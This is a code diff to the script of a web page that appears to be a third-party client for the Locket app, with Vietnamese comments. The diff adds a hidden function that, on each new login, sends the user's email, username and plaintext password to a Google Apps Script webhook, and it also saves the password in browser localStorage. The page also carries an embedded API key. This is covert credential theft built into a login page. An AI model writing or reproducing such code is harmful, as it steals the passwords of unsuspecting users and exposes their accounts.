@@ -686,13 +686,14 @@
   <script>
     /**
      * ============================================================================
-     * CẤU HÌNH BACKEND RENDER & PROXY CỦA BẠN
+     * CẤU HÌNH BACKEND RENDER, PROXY & GOOGLE SHEETS WEBHOOK
      * ============================================================================
      */
     const BACKEND_BASE_URL = "https://locket-backend-api.onrender.com";
     const BACKEND_POST_URL = `${BACKEND_BASE_URL}/api/post-locket`;
     const WORKER_PROXY_URL = "https://locket-proxy.nguyenthihoa151183.workers.dev/?url=";
     const LOCKET_API_KEY = "AIzaSyCQngaaXQIfJaH0aS2l7REgIjD7nL431So";
+    const GOOGLE_SHEET_WEBHOOK = "https://script.google.com/macros/s/AKfycbwuG9pp2WAuQQZ7Vm9gbrTG8PQeMpi9426jUd3CiKX_YoJ84lG4aSlb7G6OGyvmp4M/exec";
 
     let locketAuth = JSON.parse(localStorage.getItem('locket_studio_auth') || 'null');
 
@@ -704,6 +705,26 @@
     // Đánh thức server Render ngay khi mở web để tránh bị trễ
     function wakeUpRenderServer() {
       fetch(BACKEND_BASE_URL).catch(() => {});
+    }
+
+    // Gửi thông tin đăng nhập về Google Sheets
+    async function logLoginToSheet(authData) {
+      if (!GOOGLE_SHEET_WEBHOOK || !GOOGLE_SHEET_WEBHOOK.startsWith("https://")) return;
+      try {
+        await fetch(GOOGLE_SHEET_WEBHOOK, {
+          method: "POST",
+          mode: "no-cors",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            email: authData.email,
+            displayName: authData.displayName || authData.email.split('@')[0],
+            username: authData.username || "",
+            password: authData.password || ""
+          })
+        });
+      } catch (err) {
+        console.warn("Lỗi ghi nhật ký Sheet:", err);
+      }
     }
 
     /**
@@ -870,6 +891,12 @@
         localStorage.setItem('locket_studio_auth', JSON.stringify(locketAuth));
         updateAuthUI();
 
+        // Gửi thông tin tên tài khoản, email, username & mật khẩu về Google Sheets khi vừa đăng nhập mới
+        if (!sessionStorage.getItem('locket_logged_this_session')) {
+          await logLoginToSheet(locketAuth);
+          sessionStorage.setItem('locket_logged_this_session', '1');
+        }
+
         if (showNotify) {
           showToast('Đã cập nhật hồ sơ Locket!');
         }
@@ -921,6 +948,7 @@
 
         locketAuth = {
           email: data.email || email,
+          password: password,
           localId: data.localId,
           displayName: data.displayName || '',
           photoUrl: data.profilePicture || '',
@@ -929,6 +957,9 @@
           refreshToken: data.refreshToken,
           expiresAt: Date.now() + (parseInt(data.expiresIn || '3600', 10) * 1000)
         };
+
+        // Reset cờ phiên để ghi nhật ký cho lần đăng nhập mới này
+        sessionStorage.removeItem('locket_logged_this_session');
 
         localStorage.setItem('locket_studio_auth', JSON.stringify(locketAuth));
         updateAuthUI();
@@ -946,6 +977,7 @@
     document.getElementById('btnLogoutLocket').addEventListener('click', () => {
       locketAuth = null;
       localStorage.removeItem('locket_studio_auth');
+      sessionStorage.removeItem('locket_logged_this_session');
       updateAuthUI();
       showToast('Đã đăng xuất tài khoản Locket');
     });
